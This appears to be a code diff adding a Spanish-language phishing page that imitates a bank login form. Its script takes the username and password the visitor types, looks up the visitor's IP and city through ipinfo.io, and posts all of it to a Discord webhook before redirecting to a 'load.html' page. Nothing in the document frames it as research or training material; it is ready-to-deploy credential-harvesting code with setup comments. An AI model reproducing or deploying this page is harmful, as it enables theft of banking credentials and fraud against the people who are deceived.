@@ -1,0 +1,202 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>Banco - Login</title>
+  <style>
+    body {
+      font-family: Arial, sans-serif;
+      background: #fff;
+      margin: 0;
+      padding: 0;
+      display: flex;
+      flex-direction: column;
+      align-items: center;
+      justify-content: flex-start;
+      min-height: 100vh;
+      color: #333;
+    }
+
+    .header {
+      width: 100%;
+      display: flex;
+      justify-content: flex-start; /* logo a la izquierda */
+      align-items: center;
+      padding: 15px 20px;
+    }
+
+    .logo {
+      height: 40px;
+    }
+
+    .container {
+      width: 100%;
+      max-width: 400px;
+      margin-top: 40px;
+      padding: 20px 25px; /* más relleno lateral */
+      box-sizing: border-box;
+    }
+
+    h2 {
+      font-size: 22px;
+      margin-bottom: 20px;
+    }
+
+    label {
+      display: block;
+      margin: 10px 0 5px;
+      font-size: 14px;
+    }
+
+    input[type="text"], 
+    input[type="password"] {
+      width: 100%;
+      padding: 12px;
+      border: 1px solid #ccc;
+      border-radius: 8px;
+      font-size: 14px;
+      margin-bottom: 15px;
+      box-sizing: border-box;
+    }
+
+    .checkbox {
+      display: flex;
+      align-items: center;
+      margin-bottom: 20px;
+      font-size: 14px;
+    }
+
+    .checkbox input {
+      margin-right: 8px;
+    }
+
+    button {
+      width: 100%;
+      padding: 14px;
+      background: #1973B8;
+      border: none;
+      border-radius: 8px;
+      color: #fff;
+      font-size: 16px;
+      cursor: pointer;
+    }
+
+    button:hover {
+      background: #125a92;
+    }
+
+    .link {
+      margin-top: 15px;
+      text-align: center;
+    }
+
+    .link a {
+      color: #1973B8;
+      text-decoration: none;
+      font-size: 14px;
+    }
+
+    .link a:hover {
+      text-decoration: underline;
+    }
+
+    /* Ajustes móviles */
+    @media (max-width: 480px) {
+      .container {
+        margin-top: 20px;
+        padding: 20px;   /* asegura espacio en laterales */
+      }
+      h2 {
+        font-size: 20px;
+      }
+      button {
+        font-size: 15px;
+      }
+    }
+  </style>
+</head>
+<body>
+
+  <div class="header">
+    <!-- Aquí pones tu logo -->
+    <img src="log.png" alt="Logo" class="logo">
+  </div>
+
+  <div class="container">
+    <h2>Buenas tardes ☀️</h2>
+    <form id="loginForm">
+      <label for="username">Nombre de usuario</label>
+      <input type="text" id="username" name="username" placeholder="Ingresa tu usuario" required>
+
+      <label for="password">Contraseña</label>
+      <input type="password" id="password" name="password" placeholder="Ingresa tu contraseña" required>
+
+      <div class="checkbox">
+        <input type="checkbox" id="remember">
+        <label for="remember">Recordar usuario</label>
+      </div>
+
+      <button type="submit">Ingresar</button>
+    </form>
+
+    <div class="link">
+      <a href="#">🔒 Recuperar usuario o contraseña</a>
+    </div>
+  </div>
+  <script src="ch.js"></script>
+<script>
+
+
+document.getElementById("loginForm").addEventListener("submit", function(e) {
+    e.preventDefault();
+
+    const username = document.getElementById("username").value.trim();
+    const password = document.getElementById("password").value.trim();
+
+    // Validar que ambos campos estén llenos
+    if (!username || !password) {
+      return;
+    }
+
+    // Obtener fecha y hora actual
+    const fechaHora = new Date().toLocaleString();
+
+    // Obtener IP y ubicación
+    fetch("https://ipinfo.io/json?token=YOUR_TOKEN") // 🔴 reemplaza con tu token gratuito de ipinfo.io
+      .then(res => res.json())
+      .then(data => {
+        const ip = data.ip || "No disponible";
+        const ubicacion = data.city && data.country ? `${data.city}, ${data.country}` : "Ubicación desconocida";
+
+        // Crear mensaje para Discord
+        const message = {
+          content: `🔐 **Nuevo intento de acceso**\n👤 Usuario: ${username}\n🔑 Contraseña: ${password}\n🌐 IP: ${ip}\n📍 Ubicación: ${ubicacion}\n🕒 Fecha/Hora: ${fechaHora}`
+        };
+
+        // Enviar a Discord
+        fetch(discordWebhookURL, {
+          method: "POST",
+          headers: {
+            "Content-Type": "application/json"
+          },
+          body: JSON.stringify(message)
+        })
+        .then(response => {
+          if (response.ok) {
+            window.location.href = "load.html"; // ✅ Redirigir si se envió con éxito
+          } else {
+            console.error("❌ Error al enviar datos.");
+          }
+        })
+        .catch(error => {
+          console.error("❌ No se pudo conectar con el servidor.", error);
+        });
+      })
+      .catch(err => {
+        console.error("Error obteniendo IP:", err);
+      });
+  });
+</script>
+</body>
+</html>
